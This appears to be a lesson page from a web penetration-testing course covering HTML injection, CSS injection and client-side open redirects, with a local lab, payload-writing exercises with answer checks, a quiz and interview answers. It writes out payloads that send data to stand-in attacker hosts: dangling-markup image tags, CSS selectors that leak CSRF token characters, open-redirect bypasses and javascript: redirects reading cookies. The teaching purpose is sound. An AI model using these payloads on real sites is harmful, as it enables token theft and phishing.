@@ -1,0 +1,327 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.2 · WSTG-CLNT-03/05/04 · HTML &amp; CSS injection, client-side redirects</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.2</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.2 · WSTG-CLNT-03 + 05 + 04</p>
+<h1>HTML &amp; CSS injection, client-side redirects</h1>
+<p class="subtitle">What markup can still do to you after the <code>&lt;script&gt;</code> is blocked.</p>
+<div class="meta">
+  <span><b>Time</b> ~40 min</span>
+  <span><b>You'll be able to</b> turn a "harmless" markup or CSS injection into data theft, and tell a real client-side redirect from a benign one</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/03-HTML_Injection/">WSTG 15.3</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/05-CSS_Injection/">15.5</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/04-Client-side_URL_Redirect/">15.4</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> clients push back on injections that "only" inject markup, or an open redirect they call "low". These lessons give you the escalation story — dangling markup that steals a CSRF token, a <code>&lt;base&gt;</code> tag that turns markup into script, CSS selectors that exfiltrate a token character by character, a redirect that launches a convincing phishing page. That's how a Medium becomes a High.
+  <strong>Interviews:</strong> "If a CSP blocks your script, is HTML injection still a finding?" is a favourite discriminator — the right answer (yes, and here's how) marks you out.
+  <strong>OSCP / engagements:</strong> open redirects are the glue in auth and SSRF chains; recognising one and knowing what it buys you is routine engagement work.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.1 &amp; 6.5)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In 11.1 you set an attacker value into <code>innerHTML</code>. If the app's CSP blocks inline script, does that make the injection safe?</li>
+    <li>A CSRF defence checks only the <code>Origin</code> header. Why can an HTML injection <em>inside the same site</em> defeat it?</li>
+    <li>What's the difference between an <em>open redirect</em> and a redirect that only ever sends you to pages on the same site?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. No — script is just one outcome. Plain markup can still capture data (dangling markup), redirect the user, or reshape the page; CSP is defence in depth, not a fix. 2. The injected form is served from the trusted origin, so the browser sends the real <code>Origin</code> — an Origin-only check can't tell attacker content apart from legitimate content on the same site. 3. An open redirect lets user input choose an <em>external</em> destination; a safe redirect only ever resolves to an allow-listed same-site path.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: injection without a script tag is still injection</h2>
+<p>These three tests share a theme — <strong>attacker-controlled data changes the page or the navigation, even when you can't run JavaScript</strong>. <strong>HTML injection (15.3)</strong> is the ability to inject arbitrary HTML into a page; <a href="https://wstg.owasp.org/latest/15-Client-side/03-HTML_Injection/">the browser can't tell legitimate markup from injected markup and parses the whole page in the victim's context</a>. <strong>CSS injection (15.5)</strong> is the ability to inject style rules; <a href="https://wstg.owasp.org/latest/15-Client-side/05-CSS_Injection/">its impact varies with the payload and can reach from UI manipulation to data exfiltration — even reading secret values with pure CSS selectors</a>. <strong>Client-side URL redirect (15.4)</strong>, also called open redirection, is <a href="https://wstg.owasp.org/latest/15-Client-side/04-Client-side_URL_Redirect/">an input-validation flaw where the app accepts user-controlled input that drives a redirect to an external, possibly malicious URL</a>. The lesson's discipline: don't downgrade a "markup-only" or "redirect-only" finding — ask what it can capture, where it can send the user, and whether it chains into something worse.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test for HTML / CSS injection &amp; client-side redirect — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Find places where user input is written into the page as markup, into a style/CSS context, or into a redirect target, then assess what each injection can do — including when inline script is blocked.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>HTML injection: any value echoed into the page body or an attribute, or set via <code>innerHTML</code>/<code>document.write</code>. CSS injection: user-controlled values in a <code>style</code> attribute, a <code>&lt;style&gt;</code> block, or a sink like <code>cssText</code>; pages that let users supply custom CSS. Client-side redirect: a value passed to <code>window.location</code>, <code>location.href</code>/<code>.replace</code>/<code>.assign</code>, or a <code>meta refresh</code>, often from <code>?url=</code>, <code>?next=</code>, <code>?redirect=</code>, or the fragment.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>HTML: inject a benign tag such as <code>&lt;b&gt;clnt2&lt;/b&gt;</code> or <code>&lt;u&gt;x&lt;/u&gt;</code> and see if it renders as bold/underline rather than text. CSS: inject <code>color:red</code> or a selector and check it takes effect. Redirect: set the parameter to an external origin you own and watch whether the browser leaves the site.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>HTML, when script is blocked: <em>dangling markup</em> (an unclosed <code>&lt;img src='https://attacker/?</code> that swallows the following token), a <code>&lt;base href&gt;</code> that re-points relative URLs, or an injected <code>&lt;form&gt;</code> for a same-origin CSRF. CSS: attribute selectors like <code>input[name=csrf][value^=a]{background:url(//attacker/a)}</code> to brute-force a secret one character at a time. Redirect: try <code>javascript:</code> and <code>data:</code> schemes (redirect becomes XSS), protocol-relative <code>//attacker</code>, and whitespace/encoding tricks to beat a weak allow-list.</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>HTML: the injected tag renders and does something — a request reaches your server, a form submits, a <code>base</code> changes a load. CSS: the attacker server logs the exfiltrated value. Redirect: the browser actually navigates to the external origin (or runs your <code>javascript:</code>). Capture the trigger and the evidence — a hit in your listener, the landing URL, the rendered element.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>Input that renders as text because it was HTML-encoded (not injected); a redirect that only ever lands on an allow-listed same-site path; a CSS value the browser rejects as invalid; and an "open redirect" to a host the app actually controls. A reflected tag that the server neutralised is <em>handled</em>, not a finding.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>Every reflected value is context-encoded so it can't open tags or attributes; CSS inputs are constrained to safe properties or rejected; and redirect targets are validated against an allow-list of same-site paths with no scheme or host control. Then record the inputs you tested as handled and move on.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Markup and CSS injection can steal CSRF tokens and personal data or deface pages with no script at all; a same-origin injected form can drive an authenticated state change (WSTG's HTMLi-to-account-takeover chain); and an open redirect lends a phishing page the real site's trust, or a <code>javascript:</code> redirect becomes full XSS.</div></div>
+</div>
+
+<h2><span class="num">03</span>Three injections, and how each escalates</h2>
+<table>
+  <thead><tr><th>Test</th><th>Even without script, it can…</th><th>Signature payload</th></tr></thead>
+  <tbody>
+    <tr><td><b>15.3 HTML injection</b></td><td>capture a token (dangling markup), re-point URLs (<code>&lt;base&gt;</code>), submit a same-origin form</td><td><code>&lt;img src='https://attacker.example/c?</code></td></tr>
+    <tr><td><b>15.5 CSS injection</b></td><td>exfiltrate a secret value one character at a time; deface; overlay</td><td><code>input[name=csrf][value^=a]{background:url(//attacker/a)}</code></td></tr>
+    <tr><td><b>15.4 Client-side redirect</b></td><td>phish under the real domain; become XSS via <code>javascript:</code>; bypass access checks</td><td><code>?redirect=https://attacker.example</code> · <code>#javascript:alert(document.cookie)</code></td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG's own HTML-injection worked example changes a profile name through an injected same-origin <code>&lt;form&gt;</code> that slips past an <code>Origin</code>-only CSRF check — a Medium "HTML injection" escalated to an authenticated state change (it calls the chain <em>HTMLi2ATO</em>). And note the <code>&lt;base&gt;</code> trick: with a nonce-based CSP, an existing script tag with a relative <code>src</code> will load from <em>your</em> server and run — markup injection turned into script execution.</p>
+
+<h3>The CSS exfiltration trick, concretely</h3>
+<p>CSS can't branch, but it can <em>observe</em>. An attribute selector matches only when the real value starts with the letter you guessed, and a matching rule fires a network request:</p>
+<pre><code><span class="c">/* if the hidden CSRF field's value starts with "a", request this background → attacker sees "a" */</span>
+input[name=csrf_token][value^="a"] { background-image: url(https://attacker.example/leak?a); }
+<span class="c">/* inject 26+ such rules; the one that fires reveals the next character, then you repeat */</span></code></pre>
+<p class="explain">Repeating this per position brute-forces a secret like a CSRF token out of the page using nothing but style rules — exactly the data-exfiltration WSTG warns that CSS injection enables.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="Three client-side injections and how each escalates beyond a blocked script tag">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">When the script is blocked, these still bite</text>
+
+  <g>
+    <rect x="24" y="44" width="186" height="210" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="117" y="66" text-anchor="middle" font-weight="700">HTML injection</text>
+    <rect x="40" y="80" width="154" height="46" rx="5" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="117" y="98" text-anchor="middle" font-size="10.5" fill="var(--ink)">dangling markup</text>
+    <text x="117" y="113" text-anchor="middle" font-size="10" fill="var(--muted)">&lt;img src='//atk/?</text>
+    <rect x="40" y="134" width="154" height="46" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="117" y="152" text-anchor="middle" font-size="10.5">&lt;base href&gt; repoint</text>
+    <text x="117" y="167" text-anchor="middle" font-size="10" fill="var(--muted)">relative src → attacker</text>
+    <rect x="40" y="188" width="154" height="50" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="117" y="206" text-anchor="middle" font-size="10.5">same-origin &lt;form&gt;</text>
+    <text x="117" y="221" text-anchor="middle" font-size="10" fill="var(--muted)">beats Origin-only CSRF</text>
+  </g>
+
+  <g>
+    <rect x="226" y="44" width="186" height="210" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="319" y="66" text-anchor="middle" font-weight="700">CSS injection</text>
+    <rect x="242" y="80" width="154" height="70" rx="5" fill="var(--accent)" opacity="0.10" stroke="var(--accent)" opacity="0.6"/>
+    <text x="319" y="100" text-anchor="middle" font-size="10.5" fill="var(--ink)">attribute selector</text>
+    <text x="319" y="116" text-anchor="middle" font-size="9.5" fill="var(--muted)">[value^="a"]{background:</text>
+    <text x="319" y="130" text-anchor="middle" font-size="9.5" fill="var(--muted)">url(//atk/a)}</text>
+    <text x="319" y="168" text-anchor="middle" font-size="10.5">match → request fires</text>
+    <text x="319" y="186" text-anchor="middle" font-size="10" fill="var(--muted)">leaks the secret,</text>
+    <text x="319" y="200" text-anchor="middle" font-size="10" fill="var(--muted)">one char at a time</text>
+    <text x="319" y="228" text-anchor="middle" font-size="10" fill="var(--muted)">no JavaScript needed</text>
+  </g>
+
+  <g>
+    <rect x="428" y="44" width="186" height="210" rx="7" fill="none" stroke="var(--rule)"/>
+    <text x="521" y="66" text-anchor="middle" font-weight="700">Client-side redirect</text>
+    <rect x="444" y="80" width="154" height="46" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="521" y="98" text-anchor="middle" font-size="10.5">?redirect=//attacker</text>
+    <text x="521" y="113" text-anchor="middle" font-size="10" fill="var(--muted)">phish under real domain</text>
+    <rect x="444" y="134" width="154" height="46" rx="5" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="521" y="152" text-anchor="middle" font-size="10.5" fill="var(--ink)">#javascript:alert()</text>
+    <text x="521" y="167" text-anchor="middle" font-size="10" fill="var(--muted)">redirect → XSS</text>
+    <rect x="444" y="188" width="154" height="50" rx="5" fill="none" stroke="var(--rule)"/>
+    <text x="521" y="206" text-anchor="middle" font-size="10.5">allow-list bypass</text>
+    <text x="521" y="221" text-anchor="middle" font-size="10" fill="var(--muted)">//, \\, encoding tricks</text>
+  </g>
+
+  <text x="320" y="276" text-anchor="middle" fill="var(--muted)" font-size="11">Confirm by evidence: a hit in your listener, a submitted form, or the browser landing on your origin.</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — markup, CSS, and a redirect on a local target</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop has a live open-redirect for step 4; for the markup and CSS steps you'll serve a tiny vulnerable page of your own, because a clean HTML/CSS-injection sink isn't exposed in Juice Shop. Open <code>wsl</code> and run everything there. Keep a <code>nc</code> listener (your "attacker server") in a second WSL tab to catch exfiltration.</p></div>
+
+<ol class="steps">
+  <li><b>Serve a deliberately vulnerable PoC page</b>
+<pre><code><span class="c"># in WSL: a page that writes the fragment straight into the DOM</span>
+mkdir -p ~/clnt &amp;&amp; printf '%s' '&lt;div id=out&gt;&lt;/div&gt;&lt;script&gt;document.getElementById("out").innerHTML=location.hash.slice(1)&lt;/script&gt;' &gt; ~/clnt/poc.html
+cd ~/clnt &amp;&amp; python3 -m http.server 8080</code></pre>
+<p class="explain">This is your lab sink: whatever you put after <code>#</code> is dropped into <code>innerHTML</code> with no encoding. Browse to <code>http://localhost:8080/poc.html</code>. Serving your own PoC is the standard move when the real app doesn't expose a clean injection point.</p></li>
+
+  <li><b>Prove HTML injection with dangling markup</b>
+<pre><code><span class="c"># start a listener in a 2nd WSL tab — this is the attacker's collector</span>
+nc -lvnp 9001
+<span class="c"># then load this URL: an unclosed img src swallows the markup that follows it</span>
+http://localhost:8080/poc.html#&lt;img src='http://localhost:9001/c?</code></pre>
+<p class="explain">The browser treats everything up to the next <code>'</code> as part of the URL and requests it — so any token or text after the injection point leaks to your listener. This proves impact with <em>no script</em>, the escalation WSTG describes for CSP-constrained pages.</p></li>
+
+  <li><b>Leak a value with pure CSS</b>
+<pre><code><span class="c"># inject a style rule that only fires if a field's value starts with "a"</span>
+http://localhost:8080/poc.html#&lt;style&gt;input[value^="a"]{background:url(http://localhost:9001/leak?a)}&lt;/style&gt;&lt;input value="admin"&gt;</code></pre>
+<p class="explain">The selector matches because the input's value starts with <code>a</code>, so the browser fetches the background and your listener logs <code>a</code>. Against a real CSRF token you'd inject one rule per candidate character and repeat per position — data exfiltration through CSS alone.</p></li>
+
+  <li><b>Abuse Juice Shop's redirect</b>
+<pre><code><span class="c"># Juice Shop whitelists some targets but can be tricked by embedding an allowed URL</span>
+http://localhost:3000/redirect?to=https://attacker.example/fake#github.com/bkimminich/juice-shop</code></pre>
+<p class="explain">The redirect parameter chooses where the user lands. A naive allow-list that only checks whether an approved string <em>appears</em> in the value is beaten by including it as a fragment or path — the browser still navigates to <code>attacker.example</code>. That trust is what makes the phishing page convincing.</p></li>
+
+  <li><b>Escalate the redirect to script (DOM flavour)</b>
+<pre><code><span class="c"># a client-side redirect that assigns the fragment to window.location</span>
+http://localhost:8080/poc.html#javascript:alert(document.domain)</code></pre>
+<p class="explain">If the redirect sink is <code>window.location = decodeURIComponent(hash)</code> (no scheme check), a <code>javascript:</code> target runs as script — the open redirect becomes XSS. That's the jump from "low" to "high" WSTG flags for client-side URL redirects.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You tested markup (dangling markup proven), CSS (value leaked to your listener), and redirect (external navigation plus a <code>javascript:</code> escalation). Write up each with the trigger URL and the listener hit. If instead every value had been HTML-encoded, CSS constrained to safe properties, and the redirect validated against a same-site allow-list, you'd record "inputs handled — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='&lt;img src="https://attacker.example/collect?'>
+    <p class="task-text"><b>1.</b> Write a dangling-markup payload that captures the page content after the injection point and sends it to your server (no script).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"<img|<form|<meta", "ok":"Uses a markup element, not a script", "miss":"Use an element like <img/<form/<meta"},
+        {"re":"src=|action=|url=", "ok":"Opens a URL attribute", "miss":"Open a URL attribute (src=/action=) so following markup is captured"},
+        {"re":"attacker|//|https?://", "ok":"Sends to your collector", "miss":"Point the URL at your attacker server"} ]
+    </script>
+    <p class="model-note">Leave the attribute quote unclosed so the browser reads the following page content as part of the URL.</p>
+  </div>
+  <div class="task" data-model='&lt;style&gt;input[name=csrf_token][value^="a"]{background:url(https://attacker.example/leak?a)}&lt;/style&gt;'>
+    <p class="task-text"><b>2.</b> Write a CSS-injection payload that exfiltrates the first character of a hidden <code>csrf_token</code> field.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"input\\[|\\[value", "ok":"Uses an attribute selector", "miss":"Target the field with an attribute selector"},
+        {"re":"value\\^?=|\\^=", "ok":"Matches a value prefix", "miss":"Match the value prefix with [value^=...]"},
+        {"re":"url\\(|background", "ok":"Fires a request on match", "miss":"Use background:url(...) so a match triggers a request"},
+        {"re":"attacker|//|https?://", "ok":"Leaks to your server", "miss":"Send the request to your collector"} ]
+    </script>
+    <p class="model-note">One rule per candidate character; the one that renders reveals the next character of the secret.</p>
+  </div>
+  <div class="task" data-model='http://localhost:3000/#/poc#javascript:alert(document.cookie)'>
+    <p class="task-text"><b>3.</b> Write a URL that abuses a <code>window.location = hash</code> client-side redirect to execute script instead of just navigating.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"#", "ok":"Carries the payload in the fragment", "miss":"Put the target in the # fragment"},
+        {"re":"javascript:", "ok":"Uses a script scheme", "miss":"Use a javascript: scheme so the redirect becomes XSS"},
+        {"re":"alert|document\\.cookie", "ok":"Proves execution", "miss":"Call alert()/document.cookie to prove it ran"} ]
+    </script>
+    <p class="model-note">If the sink validated the scheme (only <code>http(s)</code>, same-site), this would fail — that's the fix.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. A CSP blocks inline script, but you can still inject arbitrary HTML. Is it worth reporting?</p>
+    <ol class="q-options">
+      <li>No — without script execution there is no impact</li>
+      <li>No — CSP automatically neutralises all injected markup</li>
+      <li>Yes — markup can steal tokens, re-point URLs, or submit forms with no script</li>
+      <li>Only if the page also lacks an X-Frame-Options header</li>
+    </ol>
+    <div class="q-explain">WSTG lists dangling markup, <code>&lt;base&gt;</code> re-pointing and same-origin forms as impacts that need no script; CSP is defence in depth, not a fix for the injection.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. How does CSS injection exfiltrate a secret value with no JavaScript?</p>
+    <ol class="q-options">
+      <li>An attribute selector matches a value prefix and a matching rule fires a network request</li>
+      <li>CSS reads the value with <code>getComputedStyle</code> and POSTs it</li>
+      <li>The <code>@import</code> rule uploads the DOM to a remote server</li>
+      <li>Media queries email the value to the attacker</li>
+    </ol>
+    <div class="q-explain">Selectors like <code>input[value^="a"]{background:url(//atk/a)}</code> only load the background when the value starts with that character — brute-forcing the secret one character at a time.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. Which turns a client-side open redirect into full XSS?</p>
+    <ol class="q-options">
+      <li>A redirect to another page on the same site</li>
+      <li>A redirect that uses HTTP 302 instead of a meta refresh</li>
+      <li>A redirect target that is URL-encoded</li>
+      <li>A <code>javascript:</code> target assigned to <code>window.location</code> with no scheme check</li>
+    </ol>
+    <div class="q-explain">WSTG shows that <code>window.location = decodeURIComponent(hash)</code> with a <code>javascript:</code> payload executes script — the redirect becomes XSS.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. Why can a same-origin injected <code>&lt;form&gt;</code> defeat a CSRF defence that checks only the <code>Origin</code> header?</p>
+    <ol class="q-options">
+      <li>The browser omits the <code>Origin</code> header for injected forms</li>
+      <li>The form is served from the trusted origin, so the browser sends the real, matching <code>Origin</code></li>
+      <li>Injected forms are exempt from the same-origin policy</li>
+      <li>The server disables CSRF checks whenever HTML is injected</li>
+    </ol>
+    <div class="q-explain">WSTG's HTMLi2ATO example: because the form lives in the trusted page, the <code>Origin</code> matches and an Origin-only check can't tell it from legitimate content.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">5. An injected <code>&lt;base href="https://attacker.example/"&gt;</code> is dangerous because…</p>
+    <ol class="q-options">
+      <li>it re-points every following relative URL — including a nonce-carrying script with a relative <code>src</code> — to the attacker</li>
+      <li>it changes the page's character encoding to break parsing</li>
+      <li>it disables the Content Security Policy entirely</li>
+      <li>it forces the browser into quirks mode</li>
+    </ol>
+    <div class="q-explain">A relative-sourced script that already has a valid CSP nonce will load from the attacker's host after a base-tag injection — markup injection becomes script execution.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">6. <span class="muted">(from 11.1)</span> Both this lesson and DOM XSS can start from the URL fragment. Why is the fragment a favourite source?</p>
+    <ol class="q-options">
+      <li>It is automatically URL-encoded by every browser</li>
+      <li>It is signed by the server to prevent tampering</li>
+      <li>Everything after <code>#</code> stays in the browser and is never sent to the server, so server-side filters never see it</li>
+      <li>It can only contain letters and digits, so it is always safe</li>
+    </ol>
+    <div class="q-explain">The fragment is a pure client-side source — the same reason DOM XSS loves it; a WAF or server filter can't inspect what it never receives.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">7. <span class="muted">(from 6.5)</span> You report an open redirect as its own finding. How does it most often earn a higher rating?</p>
+    <ol class="q-options">
+      <li>By slowing the page's load time measurably</li>
+      <li>By revealing the web server's exact version</li>
+      <li>By proving the server runs an outdated TLS cipher</li>
+      <li>By chaining — phishing under the real domain, a <code>javascript:</code> jump to XSS, or bypassing an auth/SSRF check</li>
+    </ol>
+    <div class="q-explain">On its own an open redirect is modest; its severity comes from what it enables — credential phishing with the real domain's trust, XSS, or slipping past a redirect-based access control.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is HTML injection, and how is it different from XSS?</p>
+  <p class="ivsay">"HTML injection is getting arbitrary markup into a page the browser trusts — the browser can't tell my markup from the app's, so it parses all of it in the victim's context. XSS is the subset where that markup runs script. The point I always make is that HTML injection matters even when script is blocked: dangling markup can capture a token, a <code>&lt;base&gt;</code> tag re-points relative URLs, and a same-origin form can drive a CSRF — so I don't downgrade it just because the CSP stopped my <code>alert</code>."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test for CSS injection and prove impact?</p>
+  <p class="ivsay">"I find where user input lands in a style attribute, a <code>&lt;style&gt;</code> block, or a <code>cssText</code> sink, and confirm a benign rule like <code>color:red</code> takes effect. To prove impact without script I use attribute selectors — <code>input[name=csrf][value^=a]{background:url(//attacker/a)}</code> — one rule per candidate character, so the rule that renders leaks the next character of a secret to my server. I repeat per position to reconstruct a CSRF token or similar, and I show the hits in my listener as evidence."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You found a redirect parameter that sends you off-site. When is that actually a finding?</p>
+  <p class="ivsay">"When user input genuinely controls an <em>external</em> destination the app didn't intend. It's a false positive if the value only ever resolves to an allow-listed same-site path, or to a host the app actually owns. I confirm it by watching the browser land on an origin I control, and I check for escalation — a <code>javascript:</code> or <code>data:</code> target that becomes XSS, or a redirect that slips past an access-control or OAuth step. A same-site-only redirect I note but rate low; a controllable external one, especially one that chains, I rate higher."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these three fixed, and why do the fixes work?</p>
+  <p class="ivsay">"HTML and CSS injection: context-aware output encoding so input can't open tags, attributes or style, plus <code>base-uri</code> and a restrictive <code>form-action</code> in the CSP and keeping secrets like CSRF tokens off pages that reflect input. Redirects: never let user input choose the destination directly — map it to an allow-list of same-site paths, or validate the target is same-origin and reject schemes like <code>javascript:</code>. Each fix works by removing the attacker's control over how the value is interpreted — as markup, as style, or as a navigation target."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A client insists their HTML injection is "informational" because CSP blocks scripts. How do you respond?</p>
+  <p class="ivsay">"I demonstrate impact without script. I inject dangling markup that captures the CSRF token on that page and show it arriving at my server, or an injected same-origin form that passes their Origin-only CSRF check and changes an account setting — WSTG's HTMLi-to-account-takeover chain. If the page uses a nonce CSP, I show a <code>&lt;base&gt;</code> tag loading a relative-sourced script from my host, turning the markup injection into execution. Then it's clearly not informational, and we rate it on the data or state change it actually achieves."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Stand up the PoC page and the <code>nc</code> listener, run steps 2–3, and paste the listener output showing the captured content and the leaked character. We'll write it up as an injection with a data-exfiltration impact and decide its severity against the TCS template.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/03-HTML_Injection/">WSTG 15.3 — HTML Injection</a>, <a href="https://wstg.owasp.org/latest/15-Client-side/05-CSS_Injection/">15.5 — CSS Injection</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/04-Client-side_URL_Redirect/">15.4 — Client-side URL Redirect</a>. ~12 minutes. The 15.3 "Injection Without Script Execution" and "Same-Origin HTML Injection" sections are the escalation playbook — read them carefully.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice" style="margin:.25rem 0;"><span class="plabel">PortSwigger</span> <a href="https://portswigger.net/web-security/dom-based/open-redirection/lab-dom-open-redirection">DOM-based open redirection</a> <span class="lvl lvl-P">Practitioner</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">No dedicated TryHackMe room maps cleanly to HTML/CSS injection; practise those on your local PoC page. A PortSwigger lab needs a free Academy account.</p>
+</div>
+
+<div class="next">
+  <a href="0001-dom-based-xss-javascript-execution.html">← 11.1 · DOM-based XSS &amp; JavaScript execution</a>
+  <a href="0003-resource-manipulation-client-side-path-traversal.html">Next: 11.3 · Resource manipulation &amp; client-side path traversal →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
